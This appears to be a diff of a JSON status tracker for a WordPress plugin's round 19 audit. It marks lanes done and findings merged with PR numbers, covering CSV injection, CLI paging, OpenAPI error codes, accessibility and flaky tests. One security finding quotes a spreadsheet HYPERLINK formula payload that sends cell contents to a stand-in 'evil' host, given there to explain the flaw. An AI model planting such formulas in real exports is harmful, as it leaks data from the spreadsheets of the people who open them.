@@ -1,7 +1,7 @@
 {
-  "headline": "AI Site Connector: round 18 done, v0.30.0 released; round 19 running (5 lanes, 11 items)",
-  "updated": "2026-12-21 17:55 MST",
-  "state": "Round 18 done and v0.30.0 released (release 9ef01f7, PR #391, tag v0.30.0). Round 19 running on v0.30.0: audit done (4 lanes), 10 new findings plus R18UX-05 (skipped in round 18), 11 items, no P1 findings, 2 P2 and 9 P3, all starred round 19 and running in 5 fix lanes (asc19-creds, asc19-cli, asc19-api, asc19-admin, asc19-qa). R19-AUDIT done; no v0.31.0 release requested yet. R15-03 (review-gate pipeline bug, external tool) and DX-01 stay proposed. Q3, Q4, Q6, Q9 DECIDED by Tyler 2026-12-16.",
+  "headline": "AI Site Connector: round 19 done (5 PRs merged, unreleased on main)",
+  "updated": "2026-12-21 19:47 MST",
+  "state": "Round 19 done on v0.30.0, unreleased on main (version stays 0.30.0). All 11 starred round 19 items closed: 10 merged (#393-#397, main CI green after each) and R18UX-05 done as not reproducible. No round running; round 20 not started; no v0.31.0 release requested. R15-03 (review-gate pipeline bug, external tool), DX-01 and R20-01 (per-user application-passwords-unavailable still lists passwords) stay proposed. Q3, Q4, Q6, Q9 DECIDED by Tyler 2026-12-16.",
   "lanes": [
     {
       "id": "asc2-mcptools",
@@ -868,36 +868,36 @@
       "id": "asc19-creds",
       "what": "Round 19: R19UX-01, R19UX-02, R18UX-05. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #393 merged; R18UX-05 not reproducible"
     },
     {
       "id": "asc19-cli",
       "what": "Round 19: R19SEC-01, R19API-01. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #396 merged"
     },
     {
       "id": "asc19-api",
       "what": "Round 19: R19API-02, R19API-03, R19API-04. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #394 merged"
     },
     {
       "id": "asc19-admin",
       "what": "Round 19: R19UX-03, R19UX-04. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #395 merged"
     },
     {
       "id": "asc19-qa",
       "what": "Round 19: R19QA-01. Model: sonnet.",
       "account": "Claude worker (cli-subagents picker)",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #397 merged"
     }
   ],
   "questions": [
@@ -8232,12 +8232,13 @@
       "evidence": "includes/admin/class-admin-app-passwords.php:923 disables Generate when $https_blocked or ! $app_passwords_available. Each Rotate button (:1137) is disabled only for $https_blocked, and render_rotate_blocked_note() (:886-890) covers only plain HTTP. Rotate then fails in AI_Site_Connector_Application_Passwords::rotate() with unavailable_error() (includes/class-application-passwords.php:210-212). That happens only after the admin has confirmed 'A new one will be minted\u2026' (:1180).",
       "why": "When, for example, Wordfence blocks Application Passwords, every Rotate button is a trap: confirm dialog, reload, error. The disabled Generate button next to it shows the page already knows.",
       "fix": "Disable Rotate whenever generation is off ($generate_off), and make the blocked note give the actual reason (HTTP or Application Passwords unavailable).",
-      "status": "running",
+      "status": "done",
       "round": 19,
       "rank": 166,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-creds"
+      "lane": "asc19-creds",
+      "note": "not reproducible: Rotate never renders when Application Passwords are unavailable (list_for_user returns empty when app_passwords_available() is false); checked in PR #386 and PR #393"
     },
     {
       "id": "R18UX-06",
@@ -8334,12 +8335,14 @@
       "evidence": "includes/class-wp-cli.php:727-735 (audit-log), 1040-1071 (media-audit: filename), 1204-1261 (broken-links: url, link_text from post content), 2251-2270 (recent-changes: title), 818-841 (terms: name), 663-671 (redirects: source/target) all accept --format=csv and pass rows straight to \\WP_CLI\\Utils\\format_items('csv', ...). Docblocks advertise '> media-audit.csv', '> broken-links.csv', '> redirects.csv'. The plugin already treats this as a threat elsewhere: AI_Site_Connector_Audit_Log::csv_cell() (class-audit-log.php:829-830) for the admin audit CSV and AI_Site_Connector_Content_Inventory::csv_line() (class-content-inventory.php:476-487), which the inventory CLI uses at class-wp-cli.php:983-984. The other CSV commands skip it.",
       "why": "A Contributor or AI-operator credential can set a post title or link text such as =HYPERLINK(\"https://evil/?\"&A1,\"x\") that runs as a formula when an admin opens the CLI export in a spreadsheet, the same injection the admin CSV paths already block.",
       "fix": "Make the inventory csv_line() neutralizer a shared public helper and, when the format is csv, map every string cell of these commands through it before format_items (or print rows with that helper, as the inventory command does).",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 172,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-cli"
+      "lane": "asc19-cli",
+      "pr": 396,
+      "sha": "3109d6e"
     },
     {
       "id": "R19API-01",
@@ -8351,12 +8354,14 @@
       "evidence": "includes/mcp/class-mcp-read-tools.php:211,221 wp_list_block_parts declares page (per type) and :1059,:1113 returns truncated/next_page after MAX_PARTS_PER_TYPE=100 (:44). includes/cli/trait-cli-tool-commands.php:550-552 list_block_parts passes flag_params( $assoc, array( 'type', 'search', 'include_content' ) ) only, and its OPTIONS docblock has no --page. The CLI prints next_page: 2 but nothing can request it. R5API-11 (CLI for MCP read tools, round 10) came before R5API-18 (page added, round 11, PR 312), so the CLI was never updated. list-comments/list-users (:489,:522) also skip the MCP tools' offset/limit aliases.",
       "why": "Sites with more than 100 synced patterns, templates or template parts get a partial list from WP-CLI with no way to page further, which breaks REST/MCP/CLI parity (incomplete R5API-18 / R5API-11).",
       "fix": "Add [--page=<n>] to list-block-parts (and 'page' to its flag_params list, typed integer by field_type) plus --offset/--limit on list-comments/list-users, and cover them in the surface-parity test.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 173,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-cli"
+      "lane": "asc19-cli",
+      "pr": 396,
+      "sha": "3109d6e"
     },
     {
       "id": "R19API-02",
@@ -8368,12 +8373,14 @@
       "evidence": "includes/class-openapi.php:328-335 ERROR_RESPONSES and :644-655 responses() give every operation exactly 400/401/403/404/429/503. Routes really return 409: class-content-update.php:123 asc_conflict (expected_modified_gmt), :248,:253,:511,:621,:744; class-block-edit.php:134; class-content-batch.php:267 asc_plan_changed; class-idempotency.php:108 (key in flight). They return 422 at class-idempotency.php:206 (key reused with different args) and 413 at class-media.php:217,:238 and class-url-guard.php:652 (max_bytes).",
       "why": "Clients generated from the spec, and agents reading it, don't model the optimistic-concurrency conflict or the idempotency/size refusals, so the 'someone else edited this, re-read and retry' signal shows up as an undocumented error.",
       "fix": "Add Conflict (409), PayloadTooLarge (413) and UnprocessableEntity (422) shared responses and attach them to the operations that can emit them (content update/batch/block edit/rollback, media upload/sideload), then bump SPEC_REVISION.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 174,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-api"
+      "lane": "asc19-api",
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19API-03",
@@ -8385,12 +8392,14 @@
       "evidence": "includes/class-mcp-server.php:200-202 skips registering /mcp when AI_SITE_CONNECTOR_MCP_DISABLE is true. includes/class-discovery.php:247-275 build_payload() still always emits mcp.http, protocol_version and protocol_versions. includes/rest/class-rest-read.php:162-170 still sets surface 'both' and mcp_tool on every catalog tool, while mcp_only_tools() (:190) does check the constant and returns nothing. Nothing else in includes/ checks the constant for these documents.",
       "why": "Auto-configuring clients read /.well-known/ai-site-connector.json or GET /tools, connect to an MCP URL that answers 404 rest_no_route, and the tools catalog contradicts itself about which surfaces exist.",
       "fix": "When the constant is set, set discovery mcp to null (or add enabled:false), and have route_tools_list leave out mcp_tool and report surface 'rest' for catalog tools.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 175,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-api"
+      "lane": "asc19-api",
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19API-04",
@@ -8402,12 +8411,14 @@
       "evidence": "includes/class-paging.php:258-261 ours() uses case-sensitive strpos(route, '/ai-site-connector/v1/'), so apply_aliases() and add_block() do nothing for /AI-Site-Connector/v1/media/audit?per_page=5. WordPress matches routes with @i, and tests/runtime-smoke.sh relies on the mixed-case path. The request is dispatched, per_page is validated, but limit keeps its default and no pagination block is added. class-errors.php:244 and class-request-id.php:136 already use stripos. class-rest-controller.php:188,199 (maybe_stamp_last_request) has the same case-sensitive check, so successful mixed-case calls never update last_successful_request.",
       "why": "A client using the mixed-case path that core accepts silently gets a different page size and response shape than documented, and the Connection Test reports no recent request.",
       "fix": "Use stripos (or strtolower on both sides) in Paging::ours() and in maybe_stamp_last_request's prefix and /mcp checks, and add a unit case with a mixed-case route.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 176,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-api"
+      "lane": "asc19-api",
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19UX-01",
@@ -8419,12 +8430,14 @@
       "evidence": "includes/admin/class-admin-app-passwords.php:1117-1125 marks a row 'Expired', but its Rotate form (:1131-1137) stays enabled unless the site is on plain HTTP. The confirm text (:1180) says the new password gets 'the same scopes/IP/expiry'. AI_Site_Connector_Application_Passwords::rotate() (includes/class-application-passwords.php:237-258) copies the old extras, including the past expires_at, onto the new UUID. Every request with it is then refused by the expiry check (includes/class-permissions.php:780, App_Password_Meta::is_expired() :724-726), and the next daily sweep revokes it (includes/class-app-password-meta.php:494-510). Generate deliberately refuses a past expiry 'without creating an unusable credential' (class-admin-app-passwords.php:30-33, parse_expires_input() :704-706); Rotate bypasses that check.",
       "why": "An admin who rotates an expired credential to restore access gets a one-time connection pack that never works and is deleted by the next sweep, with only a failed pre-flight badge as a hint.",
       "fix": "Have rotate() refuse an expired password (or require a new expiry), or drop the past expires_at when minting; disable Rotate on Expired rows with an aria-describedby note pointing to Generate; add a unit test.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 177,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-creds"
+      "lane": "asc19-creds",
+      "pr": 393,
+      "sha": "f067dee"
     },
     {
       "id": "R19UX-02",
@@ -8436,12 +8449,14 @@
       "evidence": "includes/admin/class-admin-app-passwords.php:55-69: a WP_Error from parse_expires_input ('invalid_expires', :702-706), parse_ip_allowlist_input (:615+), parse_site_allowlist_input (:639+), parse_scopes_input or create_for_user goes to refuse() (:126-131). refuse() keeps the input but not the error code and only posts a flash at the top of the page. On reload, #ai_expires_at (:944), #ai_ip_allowlist (:955) and #ai_site_allowlist (:961) are refilled with the rejected value but have no aria-invalid and no inline error text in their descriptions. R18UX-06 fixed the same gap for the Setup Wizard Email field only.",
       "why": "Screen-reader and keyboard users land back on a long form refilled with a bad value and are not told which of several fields was rejected (WCAG 3.3.1).",
       "fix": "Keep the error code in the Generate Form_State, as the wizard does, and map it to its field: set aria-invalid and put the error first in that field's aria-describedby text (add a description id for the expiry field, which has none).",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 178,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-creds"
+      "lane": "asc19-creds",
+      "pr": 393,
+      "sha": "f067dee"
     },
     {
       "id": "R19UX-03",
@@ -8453,12 +8468,14 @@
       "evidence": "includes/class-updater.php:1276-1315 caches only array('error' => get_error_code()) and discards the WP_Error message: the transport error text kept by 'http_error' at :1431, the retry_after of 'rate_limited' at :1443, and 'invalid_update_pin' at :1416. The Overview Updates card (includes/admin/class-admin-overview.php:164-170) then shows a red 'Check failed (http_error)', '(invalid_update_pin)' or '(no_valid_release)' badge. The Installed Plugins row (class-updater.php:1979) shows the same code. No translatable explanation is given, the wp-config constant to fix is not named, and the card does not say when the cached error expires (error_ttl() :1503-1509).",
       "why": "An admin can't tell a timeout from a GitHub rate limit, a typo in AI_SITE_CONNECTOR_UPDATE_PIN, or a pin or soak window that simply filters out every release (which is not a failure at all).",
       "fix": "Cache a translated message (and retry time) alongside the code, and show a human sentence per known code, naming the constant for invalid_update_pin and showing no_valid_release as neutral rather than red.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 179,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-admin"
+      "lane": "asc19-admin",
+      "pr": 395,
+      "sha": "1724bc4"
     },
     {
       "id": "R19UX-04",
@@ -8470,12 +8487,14 @@
       "evidence": "includes/admin/class-admin-wizard.php:32 runs sanitize_user(..., true), so a username such as '!!!' becomes ''. create_user() then refuses it with 'invalid_username' (includes/class-user-manager.php:76-77). The kept username is '' (:42), so render_wizard() refills the field with the fresh suggestion (:189), and username_help() (:129-133) says 'The suggested name is not taken yet' with no aria-invalid. The error only appears in the top flash. A refused Administrator confirmation (:48-64) likewise only flashes: #ai_admin_confirm (:247) gets no aria-invalid or inline error, unlike the Email fix in R18UX-06.",
       "why": "The user's typed value disappears and the field's help text says everything is fine, so the error has to be found at the top of the page (WCAG 3.3.1).",
       "fix": "Keep the raw submitted username on refusal and, for 'invalid_username' or a handler-side Administrator refusal (empty error code with role administrator), set aria-invalid and put the error first in that field's help text.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 180,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-admin"
+      "lane": "asc19-admin",
+      "pr": 395,
+      "sha": "1724bc4"
     },
     {
       "id": "R19QA-01",
@@ -8487,12 +8506,27 @@
       "evidence": "includes/class-app-password-meta.php:816 add_usage() files counters under gmdate('Y-m-d') when the flush runs, and includes/class-application-passwords.php:235 names a rotated password with wp_date('Y-m-d') when rotate() runs. The tests compute the date again afterwards and index by it: tests/phpunit/test-security-r14sec.php:135 (121 requests flushed, then $extras['usage_counters'][gmdate('Y-m-d')]), tests/integration/test-security-r14sec.php:89, tests/phpunit/test-class-usage-tracker.php:65 today() helper plus :244 and :350 (the day is taken before set_extras/add_usage, then read after), and tests/integration/test-creds-r16ux.php:27 (expects 'rotated ' . wp_date('Y-m-d') after setting the site timezone to Pacific/Kiritimati at :13, so the date rolls over at 10:00 UTC, during working hours).",
       "why": "A run that crosses UTC midnight, or 10:00 UTC for the Kiritimati test, fails with an undefined-index or a name mismatch that has nothing to do with the change under test, so main CI goes red at random.",
       "fix": "Assert against the single key actually present in usage_counters (or freeze time with a pre_option/filter seam), and for the rotated name match the date suffix by regex or take it from the returned item.",
-      "status": "running",
+      "status": "merged",
       "round": 19,
       "rank": 181,
       "star": true,
       "star_round": 19,
-      "lane": "asc19-qa"
+      "lane": "asc19-qa",
+      "pr": 397,
+      "sha": "3b2ba3e"
+    },
+    {
+      "id": "R20-01",
+      "title": "Per-user wp_is_application_passwords_available_for_user=false still lists passwords; Rotate fails after confirm",
+      "category": "ux",
+      "severity": "P3",
+      "effort": "S",
+      "value": 2,
+      "evidence": "PR #393 body, R18UX-05 section",
+      "why": "",
+      "status": "proposed",
+      "round": null,
+      "star": false
     }
   ],
   "done": [
@@ -11756,11 +11790,11 @@
       "area": "Admin UI",
       "lane": "asc19-creds",
       "title": "Rotate stays enabled when Application Passwords are unavailable, though Generate is disabled",
-      "status": "running",
+      "status": "done",
       "star": true,
       "round": 19,
       "star_round": 19,
-      "note": "round 18 skipped it (see PR #386); moved to round 19"
+      "note": "not reproducible: Rotate never renders when Application Passwords are unavailable (list_for_user returns empty when app_passwords_available() is false); checked in PR #386 and PR #393"
     },
     {
       "id": "R18UX-06",
@@ -11857,100 +11891,120 @@
       "area": "Security",
       "lane": "asc19-cli",
       "title": "WP-CLI --format=csv output is not formula-neutralized (CSV injection from post/link/media text)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 396,
+      "sha": "3109d6e"
     },
     {
       "id": "R19API-01",
       "area": "MCP / API",
       "lane": "asc19-cli",
       "title": "CLI list-block-parts has no --page: R5API-18 paging never reached WP-CLI, capped at 100/type",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 396,
+      "sha": "3109d6e"
     },
     {
       "id": "R19API-02",
       "area": "MCP / API",
       "lane": "asc19-api",
       "title": "OpenAPI omits 409/413/422 that routes return (edit conflicts, upload size, idempotency)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19API-03",
       "area": "MCP / API",
       "lane": "asc19-api",
       "title": "Discovery and GET /tools still advertise MCP when AI_SITE_CONNECTOR_MCP_DISABLE is set",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19API-04",
       "area": "MCP / API",
       "lane": "asc19-api",
       "title": "Paging aliases and pagination block skipped on mixed-case routes (R18QA-03 fixed OpenAPI only)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 394,
+      "sha": "bcc0765"
     },
     {
       "id": "R19UX-01",
       "area": "Admin UI",
       "lane": "asc19-creds",
       "title": "Rotate on an expired password mints a new password that is already expired",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 393,
+      "sha": "f067dee"
     },
     {
       "id": "R19UX-02",
       "area": "Admin UI",
       "lane": "asc19-creds",
       "title": "Generate form errors (expiry, IP allowlist, sites, scopes) appear only as a page flash",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 393,
+      "sha": "f067dee"
     },
     {
       "id": "R19UX-03",
       "area": "Admin UI",
       "lane": "asc19-admin",
       "title": "Update check failures show only a raw error code; the message and retry time are dropped",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 395,
+      "sha": "1724bc4"
     },
     {
       "id": "R19UX-04",
       "area": "Admin UI",
       "lane": "asc19-admin",
       "title": "Wizard: invalid username silently replaced by the suggestion; Administrator refusal not tied to its field",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 395,
+      "sha": "1724bc4"
     },
     {
       "id": "R19QA-01",
       "area": "CI / QA",
       "lane": "asc19-qa",
       "title": "Usage-counter and rotated-name tests re-read today's date after the write (midnight flake)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 19,
-      "star_round": 19
+      "star_round": 19,
+      "pr": 397,
+      "sha": "3b2ba3e"
     }
   ],
   "version": "0.30.0"
